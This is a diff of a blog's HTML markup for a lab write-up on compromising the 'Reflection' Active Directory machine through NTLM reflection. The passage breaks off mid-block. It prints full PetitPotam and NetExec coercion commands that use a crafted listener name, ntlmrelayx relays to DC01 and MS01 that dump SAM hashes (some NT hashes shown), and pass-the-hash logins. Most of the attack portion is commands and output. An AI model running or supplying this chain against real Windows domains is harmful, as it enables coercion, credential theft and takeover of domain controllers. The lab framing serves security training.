+<figure class="highlight plaintext is-terminal"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre><span class="is-cmd"><span class="m-prompt">$ </span>PetitPotam.py -d reflection.vl -u abbie.smith -p &#x27;&lt;REDACTED&gt;&#x27; localhost1UWhRCAAAAAAAAAAAAAAAAAAAAAAAAAAAAwbEAYBAAAA DC01.reflection.vl</span>
+
+
+              ___            _        _      _        ___            _
+             | _ \   ___    | |_     (_)    | |_     | _ \   ___    | |_    __ _    _ __
+             |  _/  / -_)   |  _|    | |    |  _|    |  _/  / _ \   |  _|  / _` |  | &#x27;  \
+            _|_|_   \___|   _\__|   _|_|_   _\__|   _|_|_   \___/   _\__|  \__,_|  |_|_|_|
+          _| &quot;&quot;&quot; |_|&quot;&quot;&quot;&quot;&quot;|_|&quot;&quot;&quot;&quot;&quot;|_|&quot;&quot;&quot;&quot;&quot;|_|&quot;&quot;&quot;&quot;&quot;|_| &quot;&quot;&quot; |_|&quot;&quot;&quot;&quot;&quot;|_|&quot;&quot;&quot;&quot;&quot;|_|&quot;&quot;&quot;&quot;&quot;|_|&quot;&quot;&quot;&quot;&quot;|
+          &quot;`-0-0-&#x27;&quot;`-0-0-&#x27;&quot;`-0-0-&#x27;&quot;`-0-0-&#x27;&quot;`-0-0-&#x27;&quot;`-0-0-&#x27;&quot;`-0-0-&#x27;&quot;`-0-0-&#x27;&quot;`-0-0-&#x27;&quot;`-0-0-&#x27;
+
+              PoC to elicit machine account authentication via some MS-EFSRPC functions
+                                      by topotam (@topotam77)
+
+                     Inspired by @tifkin_ &amp; @elad_shamir previous work on MS-RPRN
+
+
+
+Trying pipe lsarpc
+[-] Connecting to ncacn_np:DC01.reflection.vl[\PIPE\lsarpc]
+[+] Connected!
+[+] Binding to c681d488-d850-11d0-8c52-00c04fd90f7e
+[+] Successfully bound!
+[-] Sending EfsRpcOpenFileRaw!
+[-] Got RPC_ACCESS_DENIED!! EfsRpcOpenFileRaw is probably PATCHED!
+[+] OK! Using unpatched function!
+[-] Sending EfsRpcEncryptFileSrv!
+[+] Got expected ERROR_BAD_NETPATH exception!!
+[+] Attack worked!</pre></div></figure>
 <p><img loading="lazy" decoding="async" src="/Pwning-Reflection-Using-NTLM-Reflection/petitpotam.png" alt="PetitPotam coercion output"><br>We can also use the <code class="nb">coerce_plus</code> module from Netexec</p>
-<figure class="highlight plaintext is-terminal"><div class="code-bar"><span class="code-lang">Terminal</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line is-cmd"><span class="m-prompt">➜  </span>nxc smb DC01.reflection.vl -u abbie.smith -p &#x27;&lt;REDACTED&gt;&#x27; -M coerce_plus -o METHOD=Petitpotam LISTENER=localhost1UWhRCAAAAAAAAAAAAAAAAAAAAAAAAAAAAwbEAYBAAAA</span><br><span class="line is-out">SMB         10.10.201.85    445    DC01             [*] Windows Server 2022 Build 20348 x64 (name:DC01) (domain:reflection.vl) (signing:False) (SMBv1:False)</span><br><span class="line is-out">SMB         10.10.201.85    445    DC01             [+] reflection.vl\abbie.smith:&lt;REDACTED&gt;</span><br><span class="line is-out">COERCE_PLUS 10.10.201.85    445    DC01             VULNERABLE, PetitPotam</span><br><span class="line is-out">COERCE_PLUS 10.10.201.85    445    DC01             Exploit Success, lsarpc\EfsRpcAddUsersToFile</span><br></pre></td></tr></table></div></figure>
+<figure class="highlight plaintext is-terminal"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre><span class="is-cmd"><span class="m-prompt">$ </span>nxc smb DC01.reflection.vl -u abbie.smith -p &#x27;&lt;REDACTED&gt;&#x27; -M coerce_plus -o METHOD=Petitpotam LISTENER=localhost1UWhRCAAAAAAAAAAAAAAAAAAAAAAAAAAAAwbEAYBAAAA</span>
+SMB         10.10.201.85    445    DC01             [*] Windows Server 2022 Build 20348 x64 (name:DC01) (domain:reflection.vl) (signing:False) (SMBv1:False)
+SMB         10.10.201.85    445    DC01             [+] reflection.vl\abbie.smith:&lt;REDACTED&gt;
+COERCE_PLUS 10.10.201.85    445    DC01             VULNERABLE, PetitPotam
+COERCE_PLUS 10.10.201.85    445    DC01             Exploit Success, lsarpc\EfsRpcAddUsersToFile</pre></div></figure>
 <h3 id="Attack-Worked"><a href="#Attack-Worked" class="headerlink" title="Attack Worked"></a>Attack Worked</h3><p>As you can see, the attack was successful, and we were able to perform a SAM dump because the SYSTEM token was used for authentication</p>
-<figure class="highlight plaintext is-terminal is-folded" style="--fold-lines:30"><div class="code-bar"><span class="code-lang">Terminal</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line is-cmd"><span class="m-prompt">➜  </span>ntlmrelayx.py -t &quot;smb://DC01.reflection.vl&quot; -smb2support</span><br><span class="line is-out">Impacket v0.13.0.dev0+20250415.195618.c384b5fb - Copyright Fortra, LLC and its affiliated companies</span><br><span class="line is-out"></span><br><span class="line is-out">[*] Protocol Client IMAP loaded..</span><br><span class="line is-out">[*] Protocol Client IMAPS loaded..</span><br><span class="line is-out">[*] Protocol Client LDAP loaded..</span><br><span class="line is-out">[*] Protocol Client LDAPS loaded..</span><br><span class="line is-out">[*] Protocol Client SMTP loaded..</span><br><span class="line is-out">[*] Protocol Client RPC loaded..</span><br><span class="line is-out">[*] Protocol Client HTTP loaded..</span><br><span class="line is-out">[*] Protocol Client HTTPS loaded..</span><br><span class="line is-out">[*] Protocol Client DCSYNC loaded..</span><br><span class="line is-out">[*] Protocol Client SMB loaded..</span><br><span class="line is-out">[*] Protocol Client MSSQL loaded..</span><br><span class="line is-out">[*] Running in relay mode to single host</span><br><span class="line is-out">[*] Setting up SMB Server on port 445</span><br><span class="line is-out">[*] Setting up HTTP Server on port 80</span><br><span class="line is-out">[*] Setting up WCF Server on port 9389</span><br><span class="line is-out">[*] Setting up RAW Server on port 6666</span><br><span class="line is-out">[*] Multirelay disabled</span><br><span class="line is-out"></span><br><span class="line is-out">[*] Servers started, waiting for connections</span><br><span class="line is-out">[*] SMBD-Thread-5 (process_request_thread): Received connection from 10.10.163.37, attacking target smb://DC01.reflection.vl</span><br><span class="line is-out">[*] Authenticating against smb://DC01.reflection.vl as / SUCCEED</span><br><span class="line is-out">[*] SMBD-Thread-7 (process_request_thread): Received connection from 10.10.163.37, attacking target smb://DC01.reflection.vl</span><br><span class="line is-out">[*] Service RemoteRegistry is in stopped state</span><br><span class="line is-out">[*] Authenticating against smb://DC01.reflection.vl as / SUCCEED</span><br><span class="line is-out">[*] Starting service RemoteRegistry</span><br><span class="line is-out">[*] Target system bootKey: 0xfcb176024780bc221b4c7b3f35e16dfd</span><br><span class="line is-out">[*] Target system bootKey: 0xfcb176024780bc221b4c7b3f35e16dfd</span><br><span class="line is-out">[*] Dumping local SAM hashes (uid:rid:lmhash:nthash)</span><br><span class="line is-out">[*] Dumping local SAM hashes (uid:rid:lmhash:nthash)</span><br><span class="line is-out">Administrator:500:aad3b435b51404eeaad3b435b51404ee:&lt;REDACTED&gt;:::</span><br><span class="line is-out">Administrator:500:aad3b435b51404eeaad3b435b51404ee:&lt;REDACTED&gt;:::</span><br><span class="line is-out">Guest:501:aad3b435b51404eeaad3b435b51404ee:31d6cfe0d16ae931b73c59d7e0c089c0:::</span><br><span class="line is-out">Guest:501:aad3b435b51404eeaad3b435b51404ee:31d6cfe0d16ae931b73c59d7e0c089c0:::</span><br><span class="line is-out">DefaultAccount:503:aad3b435b51404eeaad3b435b51404ee:31d6cfe0d16ae931b73c59d7e0c089c0:::</span><br><span class="line is-out">DefaultAccount:503:aad3b435b51404eeaad3b435b51404ee:31d6cfe0d16ae931b73c59d7e0c089c0:::</span><br><span class="line is-out">[*] Done dumping SAM hashes for host: dc01.reflection.vl</span><br><span class="line is-out">[*] Done dumping SAM hashes for host: dc01.reflection.vl</span><br><span class="line is-out">[*] Stopping service RemoteRegistry</span><br></pre></td></tr></table></div><div class="code-expand"><button type="button" aria-expanded="false" data-expand-code data-label="Show all 41 lines">Show all 41 lines</button></div></figure>
+<figure class="highlight plaintext is-terminal is-folded" style="--fold-lines:30"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre><span class="is-cmd"><span class="m-prompt">$ </span>ntlmrelayx.py -t &quot;smb://DC01.reflection.vl&quot; -smb2support</span>
+Impacket v0.13.0.dev0+20250415.195618.c384b5fb - Copyright Fortra, LLC and its affiliated companies
+
+[*] Protocol Client IMAP loaded..
+[*] Protocol Client IMAPS loaded..
+[*] Protocol Client LDAP loaded..
+[*] Protocol Client LDAPS loaded..
+[*] Protocol Client SMTP loaded..
+[*] Protocol Client RPC loaded..
+[*] Protocol Client HTTP loaded..
+[*] Protocol Client HTTPS loaded..
+[*] Protocol Client DCSYNC loaded..
+[*] Protocol Client SMB loaded..
+[*] Protocol Client MSSQL loaded..
+[*] Running in relay mode to single host
+[*] Setting up SMB Server on port 445
+[*] Setting up HTTP Server on port 80
+[*] Setting up WCF Server on port 9389
+[*] Setting up RAW Server on port 6666
+[*] Multirelay disabled
+
+[*] Servers started, waiting for connections
+[*] SMBD-Thread-5 (process_request_thread): Received connection from 10.10.163.37, attacking target smb://DC01.reflection.vl
+[*] Authenticating against smb://DC01.reflection.vl as / SUCCEED
+[*] SMBD-Thread-7 (process_request_thread): Received connection from 10.10.163.37, attacking target smb://DC01.reflection.vl
+[*] Service RemoteRegistry is in stopped state
+[*] Authenticating against smb://DC01.reflection.vl as / SUCCEED
+[*] Starting service RemoteRegistry
+[*] Target system bootKey: 0xfcb176024780bc221b4c7b3f35e16dfd
+[*] Target system bootKey: 0xfcb176024780bc221b4c7b3f35e16dfd
+[*] Dumping local SAM hashes (uid:rid:lmhash:nthash)
+[*] Dumping local SAM hashes (uid:rid:lmhash:nthash)
+Administrator:500:aad3b435b51404eeaad3b435b51404ee:&lt;REDACTED&gt;:::
+Administrator:500:aad3b435b51404eeaad3b435b51404ee:&lt;REDACTED&gt;:::
+Guest:501:aad3b435b51404eeaad3b435b51404ee:31d6cfe0d16ae931b73c59d7e0c089c0:::
+Guest:501:aad3b435b51404eeaad3b435b51404ee:31d6cfe0d16ae931b73c59d7e0c089c0:::
+DefaultAccount:503:aad3b435b51404eeaad3b435b51404ee:31d6cfe0d16ae931b73c59d7e0c089c0:::
+DefaultAccount:503:aad3b435b51404eeaad3b435b51404ee:31d6cfe0d16ae931b73c59d7e0c089c0:::
+[*] Done dumping SAM hashes for host: dc01.reflection.vl
+[*] Done dumping SAM hashes for host: dc01.reflection.vl
+[*] Stopping service RemoteRegistry</pre></div><div class="code-expand"><button type="button" aria-expanded="false" data-expand-code data-label="Show all 41 lines">Show all 41 lines</button></div></figure>
 <p><img loading="lazy" decoding="async" src="/Pwning-Reflection-Using-NTLM-Reflection/attack-worked.png" alt="Output showing the NTLM reflection attack worked"></p>
 <p>The hash of the administrator works on <code class="nb">DC01</code></p>
-<figure class="highlight plaintext is-terminal"><div class="code-bar"><span class="code-lang">Terminal</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line is-cmd"><span class="m-prompt">➜  </span>nxc smb DC01.reflection.vl -u administrator -H &lt;REDACTED&gt;</span><br><span class="line is-out">SMB         10.10.163.37    445    DC01             [*] Windows Server 2022 Build 20348 x64 (name:DC01) (domain:reflection.vl) (signing:False) (SMBv1:False)</span><br><span class="line is-out">SMB         10.10.163.37    445    DC01             [+] reflection.vl\administrator:&lt;REDACTED&gt; (Pwn3d!)</span><br></pre></td></tr></table></div></figure>
+<figure class="highlight plaintext is-terminal"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre><span class="is-cmd"><span class="m-prompt">$ </span>nxc smb DC01.reflection.vl -u administrator -H &lt;REDACTED&gt;</span>
+SMB         10.10.163.37    445    DC01             [*] Windows Server 2022 Build 20348 x64 (name:DC01) (domain:reflection.vl) (signing:False) (SMBv1:False)
+SMB         10.10.163.37    445    DC01             [+] reflection.vl\administrator:&lt;REDACTED&gt; (Pwn3d!)</pre></div></figure>
 <p>In the same way, we can target <code class="nb">MS01</code> and <code class="nb">WS01</code></p>
 <h4 id="MS01"><a href="#MS01" class="headerlink" title="MS01"></a>MS01</h4><p>Coerce <code class="nb">MS01</code> with the same DNS record while ntlmrelayx is running</p>
-<figure class="highlight plaintext is-terminal"><div class="code-bar"><span class="code-lang">Terminal</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line is-cmd"><span class="m-prompt">➜  </span>PetitPotam.py -d reflection.vl -u abbie.smith -p &#x27;&lt;REDACTED&gt;&#x27; localhost1UWhRCAAAAAAAAAAAAAAAAAAAAAAAAAAAAwbEAYBAAAA ms01.reflection.vl</span><br><span class="line is-out"></span><br><span class="line is-out"></span><br><span class="line is-out">              ___            _        _      _        ___            _</span><br><span class="line is-out">             | _ \   ___    | |_     (_)    | |_     | _ \   ___    | |_    __ _    _ __</span><br><span class="line is-out">             |  _/  / -_)   |  _|    | |    |  _|    |  _/  / _ \   |  _|  / _` |  | &#x27;  \</span><br><span class="line is-out">            _|_|_   \___|   _\__|   _|_|_   _\__|   _|_|_   \___/   _\__|  \__,_|  |_|_|_|</span><br><span class="line is-out">          _| &quot;&quot;&quot; |_|&quot;&quot;&quot;&quot;&quot;|_|&quot;&quot;&quot;&quot;&quot;|_|&quot;&quot;&quot;&quot;&quot;|_|&quot;&quot;&quot;&quot;&quot;|_| &quot;&quot;&quot; |_|&quot;&quot;&quot;&quot;&quot;|_|&quot;&quot;&quot;&quot;&quot;|_|&quot;&quot;&quot;&quot;&quot;|_|&quot;&quot;&quot;&quot;&quot;|</span><br><span class="line is-out">          &quot;`-0-0-&#x27;&quot;`-0-0-&#x27;&quot;`-0-0-&#x27;&quot;`-0-0-&#x27;&quot;`-0-0-&#x27;&quot;`-0-0-&#x27;&quot;`-0-0-&#x27;&quot;`-0-0-&#x27;&quot;`-0-0-&#x27;&quot;`-0-0-&#x27;</span><br><span class="line is-out"></span><br><span class="line is-out">              PoC to elicit machine account authentication via some MS-EFSRPC functions</span><br><span class="line is-out">                                      by topotam (@topotam77)</span><br><span class="line is-out"></span><br><span class="line is-out">                     Inspired by @tifkin_ &amp; @elad_shamir previous work on MS-RPRN</span><br><span class="line is-out"></span><br><span class="line is-out"></span><br><span class="line is-out"></span><br><span class="line is-out">Trying pipe lsarpc</span><br><span class="line is-out">[-] Connecting to ncacn_np:ms01.reflection.vl[\PIPE\lsarpc]</span><br><span class="line is-out">[+] Connected!</span><br><span class="line is-out">[+] Binding to c681d488-d850-11d0-8c52-00c04fd90f7e</span><br><span class="line is-out">[+] Successfully bound!</span><br><span class="line is-out">[-] Sending EfsRpcOpenFileRaw!</span><br><span class="line is-out">[-] Got RPC_ACCESS_DENIED!! EfsRpcOpenFileRaw is probably PATCHED!</span><br><span class="line is-out">[+] OK! Using unpatched function!</span><br><span class="line is-out">[-] Sending EfsRpcEncryptFileSrv!</span><br><span class="line is-out">[+] Got expected ERROR_BAD_NETPATH exception!!</span><br><span class="line is-out">[+] Attack worked!</span><br></pre></td></tr></table></div></figure>
+<figure class="highlight plaintext is-terminal"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre><span class="is-cmd"><span class="m-prompt">$ </span>PetitPotam.py -d reflection.vl -u abbie.smith -p &#x27;&lt;REDACTED&gt;&#x27; localhost1UWhRCAAAAAAAAAAAAAAAAAAAAAAAAAAAAwbEAYBAAAA ms01.reflection.vl</span>
+
+
+              ___            _        _      _        ___            _
+             | _ \   ___    | |_     (_)    | |_     | _ \   ___    | |_    __ _    _ __
+             |  _/  / -_)   |  _|    | |    |  _|    |  _/  / _ \   |  _|  / _` |  | &#x27;  \
+            _|_|_   \___|   _\__|   _|_|_   _\__|   _|_|_   \___/   _\__|  \__,_|  |_|_|_|
+          _| &quot;&quot;&quot; |_|&quot;&quot;&quot;&quot;&quot;|_|&quot;&quot;&quot;&quot;&quot;|_|&quot;&quot;&quot;&quot;&quot;|_|&quot;&quot;&quot;&quot;&quot;|_| &quot;&quot;&quot; |_|&quot;&quot;&quot;&quot;&quot;|_|&quot;&quot;&quot;&quot;&quot;|_|&quot;&quot;&quot;&quot;&quot;|_|&quot;&quot;&quot;&quot;&quot;|
+          &quot;`-0-0-&#x27;&quot;`-0-0-&#x27;&quot;`-0-0-&#x27;&quot;`-0-0-&#x27;&quot;`-0-0-&#x27;&quot;`-0-0-&#x27;&quot;`-0-0-&#x27;&quot;`-0-0-&#x27;&quot;`-0-0-&#x27;&quot;`-0-0-&#x27;
+
+              PoC to elicit machine account authentication via some MS-EFSRPC functions
+                                      by topotam (@topotam77)
+
+                     Inspired by @tifkin_ &amp; @elad_shamir previous work on MS-RPRN
+
+
+
+Trying pipe lsarpc
+[-] Connecting to ncacn_np:ms01.reflection.vl[\PIPE\lsarpc]
+[+] Connected!
+[+] Binding to c681d488-d850-11d0-8c52-00c04fd90f7e
+[+] Successfully bound!
+[-] Sending EfsRpcOpenFileRaw!
+[-] Got RPC_ACCESS_DENIED!! EfsRpcOpenFileRaw is probably PATCHED!
+[+] OK! Using unpatched function!
+[-] Sending EfsRpcEncryptFileSrv!
+[+] Got expected ERROR_BAD_NETPATH exception!!
+[+] Attack worked!</pre></div></figure>
 
 <p>ntlmrelayx targets <code class="nb">MS01</code> this time and dumps its SAM</p>
-<figure class="highlight plaintext is-terminal is-folded" style="--fold-lines:30"><div class="code-bar"><span class="code-lang">Terminal</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line is-cmd"><span class="m-prompt">➜  </span>ntlmrelayx.py -t &quot;smb://MS01.reflection.vl&quot; -smb2support</span><br><span class="line is-out">Impacket v0.13.0.dev0+20250415.195618.c384b5fb - Copyright Fortra, LLC and its affiliated companies</span><br><span class="line is-out"></span><br><span class="line is-out">[*] Protocol Client IMAPS loaded..</span><br><span class="line is-out">[*] Protocol Client IMAP loaded..</span><br><span class="line is-out">[*] Protocol Client LDAPS loaded..</span><br><span class="line is-out">[*] Protocol Client LDAP loaded..</span><br><span class="line is-out">[*] Protocol Client SMTP loaded..</span><br><span class="line is-out">[*] Protocol Client RPC loaded..</span><br><span class="line is-out">[*] Protocol Client HTTPS loaded..</span><br><span class="line is-out">[*] Protocol Client HTTP loaded..</span><br><span class="line is-out">[*] Protocol Client DCSYNC loaded..</span><br><span class="line is-out">[*] Protocol Client SMB loaded..</span><br><span class="line is-out">[*] Protocol Client MSSQL loaded..</span><br><span class="line is-out">[*] Running in relay mode to single host</span><br><span class="line is-out">[*] Setting up SMB Server on port 445</span><br><span class="line is-out">[*] Setting up HTTP Server on port 80</span><br><span class="line is-out">[*] Setting up WCF Server on port 9389</span><br><span class="line is-out">[*] Setting up RAW Server on port 6666</span><br><span class="line is-out">[*] Multirelay disabled</span><br><span class="line is-out"></span><br><span class="line is-out">[*] Servers started, waiting for connections</span><br><span class="line is-out">[*] SMBD-Thread-5 (process_request_thread): Received connection from 10.10.163.38, attacking target smb://MS01.reflection.vl</span><br><span class="line is-out">[*] Authenticating against smb://MS01.reflection.vl as / SUCCEED</span><br><span class="line is-out">[*] SMBD-Thread-7 (process_request_thread): Received connection from 10.10.163.38, attacking target smb://MS01.reflection.vl</span><br><span class="line is-out">[*] Service RemoteRegistry is in stopped state</span><br><span class="line is-out">[*] Authenticating against smb://MS01.reflection.vl as / SUCCEED</span><br><span class="line is-out">[*] Starting service RemoteRegistry</span><br><span class="line is-out">[*] Target system bootKey: 0xf0093534e5f21601f5f509571855eeee</span><br><span class="line is-out">[*] Target system bootKey: 0xf0093534e5f21601f5f509571855eeee</span><br><span class="line is-out">[*] Dumping local SAM hashes (uid:rid:lmhash:nthash)</span><br><span class="line is-out">[*] Dumping local SAM hashes (uid:rid:lmhash:nthash)</span><br><span class="line is-out">Administrator:500:aad3b435b51404eeaad3b435b51404ee:&lt;REDACTED&gt;:::</span><br><span class="line is-out">Administrator:500:aad3b435b51404eeaad3b435b51404ee:&lt;REDACTED&gt;:::</span><br><span class="line is-out">Guest:501:aad3b435b51404eeaad3b435b51404ee:31d6cfe0d16ae931b73c59d7e0c089c0:::</span><br><span class="line is-out">Guest:501:aad3b435b51404eeaad3b435b51404ee:31d6cfe0d16ae931b73c59d7e0c089c0:::</span><br><span class="line is-out">DefaultAccount:503:aad3b435b51404eeaad3b435b51404ee:31d6cfe0d16ae931b73c59d7e0c089c0:::</span><br><span class="line is-out">DefaultAccount:503:aad3b435b51404eeaad3b435b51404ee:31d6cfe0d16ae931b73c59d7e0c089c0:::</span><br><span class="line is-out">WDAGUtilityAccount:504:aad3b435b51404eeaad3b435b51404ee:bb5d8648678f590b8b3051e24a985345:::</span><br><span class="line is-out">WDAGUtilityAccount:504:aad3b435b51404eeaad3b435b51404ee:bb5d8648678f590b8b3051e24a985345:::</span><br><span class="line is-out">labadm:1000:aad3b435b51404eeaad3b435b51404ee:2a50f9a04b270a24fcd474092ebd9c8e:::</span><br><span class="line is-out">[*] Done dumping SAM hashes for host: ms01.reflection.vl</span><br><span class="line is-out">labadm:1000:aad3b435b51404eeaad3b435b51404ee:2a50f9a04b270a24fcd474092ebd9c8e:::</span><br><span class="line is-out">[*] Done dumping SAM hashes for host: ms01.reflection.vl</span><br><span class="line is-out">[*] Stopping service RemoteRegistry</span><br></pre></td></tr></table></div><div class="code-expand"><button type="button" aria-expanded="false" data-expand-code data-label="Show all 45 lines">Show all 45 lines</button></div></figure>
+<figure class="highlight plaintext is-terminal is-folded" style="--fold-lines:30"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button><div class="highlight-scroll"><pre><span class="is-cmd"><span class="m-prompt">$ </span>ntlmrelayx.py -t &quot;smb://MS01.reflection.vl&quot; -smb2support</span>
+Impacket v0.13.0.dev0+20250415.195618.c384b5fb - Copyright Fortra, LLC and its affiliated companies
+
+[*] Protocol Client IMAPS loaded..
+[*] Protocol Client IMAP loaded..
+[*] Protocol Client LDAPS loaded..
+[*] Protocol Client LDAP loaded..
+[*] Protocol Client SMTP loaded..
+[*] Protocol Client RPC loaded..
+[*] Protocol Client HTTPS loaded..
+[*] Protocol Client HTTP loaded..
+[*] Protocol Client DCSYNC loaded..
+[*] Protocol Client SMB loaded..
+[*] Protocol Client MSSQL loaded..
+[*] Running in relay mode to single host
+[*] Setting up SMB Server on port 445
+[*] Setting up HTTP Server on port 80
+[*] Setting up WCF Server on port 9389
+[*] Setting up RAW Server on port 6666
+[*] Multirelay disabled
+
+[*] Servers started, waiting for connections
+[*] SMBD-Thread-5 (process_request_thread): Received connection from 10.10.163.38, attacking target smb://MS01.reflection.vl
+[*] Authenticating against smb://MS01.reflection.vl as / SUCCEED
+[*] SMBD-Thread-7 (process_request_thread): Received connection from 10.10.163.38, attacking target smb://MS01.reflection.vl
+[*] Service RemoteRegistry is in stopped state
+[*] Authenticating against smb://MS01.reflection.vl as / SUCCEED
+[*] Starting service RemoteRegistry
+[*] Target system bootKey: 0xf0093534e5f21601f5f509571855eeee
+[*] Target system bootKey: 0xf0093534e5f21601f5f509571855eeee
+[*] Dumping local SAM hashes (uid:rid:lmhash:nthash)
+[*] Dumping local SAM hashes (uid:rid:lmhash:nthash)
+Administrator:500:aad3b435b51404eeaad3b435b51404ee:&lt;REDACTED&gt;:::
+Administrator:500:aad3b435b51404eeaad3b435b51404ee:&lt;REDACTED&gt;:::
+Guest:501:aad3b435b51404eeaad3b435b51404ee:31d6cfe0d16ae931b73c59d7e0c089c0:::
+Guest:501:aad3b435b51404eeaad3b435b51404ee:31d6cfe0d16ae931b73c59d7e0c089c0:::
+DefaultAccount:503:aad3b435b51404eeaad3b435b51404ee:31d6cfe0d16ae931b73c59d7e0c089c0:::
+DefaultAccount:503:aad3b435b51404eeaad3b435b51404ee:31d6cfe0d16ae931b73c59d7e0c089c0:::
+WDAGUtilityAccount:504:aad3b435b51404eeaad3b435b51404ee:bb5d8648678f590b8b3051e24a985345:::
+WDAGUtilityAccount:504:aad3b435b51404eeaad3b435b51404ee:bb5d8648678f590b8b3051e24a985345:::
+labadm:1000:aad3b435b51404eeaad3b435b51404ee:2a50f9a04b270a24fcd474092ebd9c8e:::
+[*] Done dumping SAM hashes for host: ms01.reflection.vl
+labadm:1000:aad3b435b51404eeaad3b435b51404ee:2a50f9a04b270a24fcd474092ebd9c8e:::
+[*] Done dumping SAM hashes for host: ms01.reflection.vl
+[*] Stopping service RemoteRegistry</pre></div><div class="code-expand"><button type="button" aria-expanded="false" data-expand-code data-label="Show all 45 lines">Show all 45 lines</button></div></figure>
 
 <p>This is a local account, so we need <code class="nb">--local-auth</code></p>
-<figure class="highlight plaintext is-terminal"><div class="code-bar"><span class="code-lang">Terminal</span><span class="code-actions"><button type="button" class="code-btn" data-copy-code><svg class="icon" viewBox="0 0 24 24" width="1em" height="1em" fill="none" stroke="currentColor" stroke-width="1.75" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><rect width="14" height="14" x="8" y="8" rx="2" ry="2"/><path d="M4 16c-1.1 0-2-.9-2-2V4c0-1.1.9-2 2-2h10c1.1 0 2 .9 2 2"/></svg><span>Copy</span></button></span></div><div class="highlight-scroll"><table><tr><td class="code"><pre><span class="line is-cmd"><span class="m-prompt">➜  </span>nxc smb MS01.reflection.vl -u administrator -H &lt;REDACTED&gt; --local-auth</span><br><span class="line is-out">SMB         10.10.163.38    445    MS01             [*] Windows Server 2022 Build 20348 x64 (name:MS01) (domain:MS01) (signing:False) (SMBv1:False)</span><br><span class="line is-out">SMB         